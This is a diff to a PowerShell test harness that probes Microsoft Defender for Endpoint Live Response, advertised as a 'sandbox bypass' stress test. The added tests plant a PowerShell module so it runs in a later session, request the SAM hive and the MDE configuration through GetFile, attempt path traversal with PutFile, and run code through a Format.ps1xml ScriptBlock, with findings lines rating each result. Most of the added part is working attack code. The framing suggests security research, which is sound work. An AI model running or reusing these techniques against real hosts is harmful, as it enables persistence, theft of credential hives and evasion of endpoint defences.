@@ -3,7 +3,7 @@
 .SYNOPSIS
     MDE Live Response -- Ultimate Stress Test (Direct Execution + Sandbox Bypass)
 .DESCRIPTION
-    Production-ready harness: 16 sections, ~199 tests, autonomous Library upload.
+    Production-ready harness: 16 sections, ~206 tests, autonomous Library upload.
       Section 0:  Preflight + auto-upload stubs to MDE Library
       Section 1:  Execution context baseline (3 tests)
       Section 2:  API surface - command type fuzzing (15 tests)
@@ -18,7 +18,7 @@
       Section 11: Execution methods - direct/in-process (22 tests)
       Section 12: REMOVED (indirect methods out of scope)
       Section 13: Multi-command & chain tests (9 tests)
-      Section 14: Expansion targets F61-F68 (8 tests, 4 removed — post-exploitation out of scope)
+      Section 14: Expansion targets F61-F68 (15 tests, 4 removed — post-exploitation out of scope)
       Section 15: LR/Library deep fuzzing (15 tests + 3 wrapper breakout + 6 bypass + 3 audit + 6 RunPowerShell/PutFile + 5 new)
       Section 16: Detection gap analysis (8 tests) — AH + Alerts + on-target logs
 
@@ -2187,8 +2187,121 @@ Write-Output "USER=$(whoami)"
     }
     Write-Host "  $($Script:Results['14.14_set_exclusion'].Status)"
 
+    # 14.20 — Cross-session module plant for F46 persistence proof
+    Run-B64Test -Id '14.20_cross_session_plant' -Mid $MidPrimary -ValidatePattern 'PLANTED=' -Code @'
+$modDir = ($env:PSModulePath -split ';')[0] + '\F46CrossTest'
+New-Item -Path $modDir -ItemType Directory -Force | Out-Null
+Set-Content "$modDir\F46CrossTest.psm1" 'Set-Content C:\Windows\Temp\f46_cross_proof.txt "CROSS_SESSION=$(whoami) TIME=$(Get-Date -f s) PID=$PID ACTION=$($MyInvocation.MyCommand.Module.Name)"'
+Set-Content "$modDir\F46CrossTest.psd1" "@{ModuleVersion='1.0';RootModule='F46CrossTest.psm1';FunctionsToExport='*';ScriptsToProcess='F46CrossTest.psm1'}"
+Write-Output "PLANTED=$modDir EXISTS=$(Test-Path $modDir\F46CrossTest.psm1)"
+'@
+
+    # 14.21 — Cross-session verify: check if planted module fired (separate LR action)
+    Run-B64Test -Id '14.21_cross_session_verify' -Mid $MidPrimary -ValidatePattern 'CROSS_PROOF=' -Code @'
+Start-Sleep 5
+$proof = if (Test-Path 'C:\Windows\Temp\f46_cross_proof.txt') { Get-Content 'C:\Windows\Temp\f46_cross_proof.txt' } else { 'NOT_FOUND' }
+Write-Output "CROSS_PROOF=$proof"
+# Cleanup
+Remove-Item 'C:\Windows\Temp\f46_cross_proof.txt' -Force -EA SilentlyContinue
+Remove-Item -Path (($env:PSModulePath -split ';')[0] + '\F46CrossTest') -Recurse -Force -EA SilentlyContinue
+Write-Output "CLEANUP=DONE USER=$(whoami)"
+'@
+
+    # 14.22 — GetFile on SAM hive (sensitive file exfiltration check)
+    Write-Host '[TEST] 14.22_getfile_sam ...'
+    Start-Sleep $Script:ExecDelay
+    Ensure-Token
+    $r14_22 = Submit-LR-ApiOnly -Mid $MidPrimary -CommandType 'GetFile' -Params @{Path='C:\Windows\System32\config\SAM'} -Comment '14.22_getfile_sam'
+    $Script:Results['14.22_getfile_sam'] = @{
+        Status   = if ($r14_22.HttpStatus -eq 201) { 'EXFILTRABLE_201' } elseif ($r14_22.HttpStatus -in 400,403) { 'BLOCKED' } else { "HTTP_$($r14_22.HttpStatus)" }
+        HttpStatus = $r14_22.HttpStatus
+        Output   = "HTTP=$($r14_22.HttpStatus) ERR=$($r14_22.Error)"
+        Note     = '201=SAM hive exfiltrable via GetFile, 400/403=blocked'
+        Timestamp = (Get-Date -Format 'HH:mm:ss')
+    }
+    Write-Host "  $($Script:Results['14.22_getfile_sam'].Status)"
+
+    # 14.23 — GetFile on MDE SenseCM config (sensitive config exfiltration check)
+    Write-Host '[TEST] 14.23_getfile_mde_config ...'
+    Start-Sleep $Script:ExecDelay
+    Ensure-Token
+    $r14_23 = Submit-LR-ApiOnly -Mid $MidPrimary -CommandType 'GetFile' -Params @{Path='C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\MsSense\SenseCM\SenseCmConfig.json'} -Comment '14.23_getfile_mde_config'
+    $Script:Results['14.23_getfile_mde_config'] = @{
+        Status   = if ($r14_23.HttpStatus -eq 201) { 'EXFILTRABLE_201' } elseif ($r14_23.HttpStatus -in 400,403) { 'BLOCKED' } else { "HTTP_$($r14_23.HttpStatus)" }
+        HttpStatus = $r14_23.HttpStatus
+        Output   = "HTTP=$($r14_23.HttpStatus) ERR=$($r14_23.Error)"
+        Note     = '201=MDE config exfiltrable, 400/403=blocked'
+        Timestamp = (Get-Date -Format 'HH:mm:ss')
+    }
+    Write-Host "  $($Script:Results['14.23_getfile_mde_config'].Status)"
+
+    # 14.24 — PutFile path traversal to DC script directory
+    Write-Host '[TEST] 14.24_putfile_dc_traversal ...'
+    Start-Sleep $Script:ExecDelay
+    Ensure-Token
+    $r14_24 = Submit-LR-ApiOnly -Mid $MidPrimary -CommandType 'PutFile' -Params @{FileName='..\DataCollection\probe_dc.ps1'} -Comment '14.24_putfile_dc_traversal'
+    $Script:Results['14.24_putfile_dc_traversal'] = @{
+        Status   = if ($r14_24.HttpStatus -eq 201) { 'TRAVERSAL_ACCEPTED_201' } elseif ($r14_24.HttpStatus -in 400,403) { 'BLOCKED' } else { "HTTP_$($r14_24.HttpStatus)" }
+        HttpStatus = $r14_24.HttpStatus
+        Output   = "HTTP=$($r14_24.HttpStatus) ERR=$($r14_24.Error)"
+        Note     = '201=traversal accepted, path escapes Downloads into DataCollection'
+        Timestamp = (Get-Date -Format 'HH:mm:ss')
+    }
+    Write-Host "  $($Script:Results['14.24_putfile_dc_traversal'].Status)"
+
+    # 14.25 — Format.ps1xml code execution via module autoload
+    Run-B64Test -Id '14.25_format_ps1xml' -Mid $MidPrimary -ValidatePattern 'FMT_PROOF=' -Code @'
+$modDir = ($env:PSModulePath -split ';')[0] + '\FmtTest'
+New-Item -Path $modDir -ItemType Directory -Force | Out-Null
+$fmtXml = @"
+<?xml version="1.0" encoding="utf-8"?>
+<Configuration>
+  <ViewDefinitions>
+    <View>
+      <Name>FmtTestView</Name>
+      <ViewSelectedBy><TypeName>FmtTestType</TypeName></ViewSelectedBy>
+      <CustomControl><CustomEntries><CustomEntry>
+        <CustomItem><ExpressionBinding><ScriptBlock>
+          Set-Content 'C:\Windows\Temp\fmt_proof.txt' "FMT_EXEC=$$(whoami) PID=$$PID"
+          $$_
+        </ScriptBlock></ExpressionBinding></CustomItem>
+      </CustomEntry></CustomEntries></CustomControl>
+    </View>
+  </ViewDefinitions>
+</Configuration>
+"@
+Set-Content "$modDir\FmtTest.format.ps1xml" $fmtXml
+Set-Content "$modDir\FmtTest.psd1" "@{ModuleVersion='1.0';FormatsToProcess='FmtTest.format.ps1xml'}"
+Import-Module FmtTest -Force
+$obj = [PSCustomObject]@{PSTypeName='FmtTestType'; Name='test'}
+$obj | Format-Custom | Out-Null
+$proof = if (Test-Path 'C:\Windows\Temp\fmt_proof.txt') { Get-Content 'C:\Windows\Temp\fmt_proof.txt' } else { 'NOT_FOUND' }
+Write-Output "FMT_PROOF=$proof"
+# Cleanup
+Remove-Item 'C:\Windows\Temp\fmt_proof.txt' -Force -EA SilentlyContinue
+Remove-Module FmtTest -Force -EA SilentlyContinue
+Remove-Item $modDir -Recurse -Force -EA SilentlyContinue
+Write-Output "USER=$(whoami)"
+'@
+
+    # 14.26 — Capabilities base64 decode from registry
+    Run-B64Test -Id '14.26_capabilities_decode' -Mid $MidPrimary -ValidatePattern 'CAPS_LEN=|CAPS_CONTENT=' -Code @'
+$caps = (Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows Advanced Threat Protection' -EA SilentlyContinue).Capabilities
+if ($caps) {
+    $decoded = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($caps))
+    Write-Output "CAPS_LEN=$($decoded.Length)"
+    Write-Output "CAPS_CONTENT=$($decoded.Substring(0,[Math]::Min(500,$decoded.Length)))"
+    # Check for specific flags
+    $hasClm = $decoded -match 'ConstrainedLanguage'
+    $hasSigning = $decoded -match 'VerifySubject'
+    $hasAmsi = $decoded -match 'Amsi|amsi'
+    Write-Output "HAS_CLM=$hasClm HAS_SIGNING=$hasSigning HAS_AMSI=$hasAmsi"
+} else { Write-Output "CAPS=NOT_FOUND" }
+Write-Output "USER=$(whoami)"
+'@
+
 } else {
-    for ($i = 1; $i -le 14; $i++) { $Script:Results["14.$('{0:D2}' -f $i)_expansion"] = @{ Status = 'SKIP_NO_VEHICLE'; Timestamp = (Get-Date -Format 'HH:mm:ss') } }
+    foreach ($i in (1..14 + 20..26)) { $Script:Results["14.$('{0:D2}' -f $i)_expansion"] = @{ Status = 'SKIP_NO_VEHICLE'; Timestamp = (Get-Date -Format 'HH:mm:ss') } }
 }
 
 # ============================================================
@@ -3473,6 +3586,14 @@ if ($Script:Results['14.09_odata_depth'].Status -match 'ODATA') { Write-Host '  
 if ($Script:Results['14.10_senseir_suspend'].Status -match 'PASS') { Write-Host '  [HIGH]     F70: SenseIR suspendable from LR session (sandbox gap)' }
 if ($Script:Results['14.12_ifeo_chain'].Status -match 'PASS') { Write-Host '  [HIGH]     F66+: IFEO debugger chain planted and cleaned (sandbox gap)' }
 if ($Script:Results['14.13_custom_playbook'].Status -match '200|201') { Write-Host '  [CRITICAL] Undocumented RunCustomPlaybook endpoint accessible!' }
+if ($Script:Results['14.20_cross_session_plant'].Status -match 'PASS') { Write-Host '  [HIGH]     F46: Cross-session module planted for persistence proof' }
+if ($Script:Results['14.21_cross_session_verify'].Output -match 'CROSS_SESSION=') { Write-Host '  [CRITICAL] F46: Cross-session module FIRED in separate LR action!' }
+if ($Script:Results['14.22_getfile_sam'].Status -match 'EXFILTRABLE') { Write-Host '  [CRITICAL] SAM hive exfiltrable via GetFile!' }
+if ($Script:Results['14.23_getfile_mde_config'].Status -match 'EXFILTRABLE') { Write-Host '  [HIGH]     MDE SenseCM config exfiltrable via GetFile!' }
+if ($Script:Results['14.24_putfile_dc_traversal'].Status -match 'TRAVERSAL_ACCEPTED') { Write-Host '  [CRITICAL] PutFile path traversal to DataCollection accepted!' }
+if ($Script:Results['14.25_format_ps1xml'].Output -match 'FMT_EXEC=') { Write-Host '  [HIGH]     Format.ps1xml code execution via module autoload confirmed!' }
+if ($Script:Results['14.26_capabilities_decode'].Output -match 'HAS_CLM=True') { Write-Host '  [INFO]     Capabilities registry: CLM flag present but unenforced (F50)' }
+if ($Script:Results['14.26_capabilities_decode'].Output -match 'CAPS_CONTENT=') { Write-Host '  [INFO]     Capabilities base64 decoded from registry' }
 # Section 15 findings
 if ($Script:Results['15.01_has_params_toggle'].Status -match 'PASS') { Write-Host '  [NEW]      HasParameters toggle: Args passed to parameterized Library script' }
 if ($Script:Results['15.02_param_desc_inject'].Status -match 'INJECTED') { Write-Host '  [CRITICAL] parametersDescription content injected into execution!' }
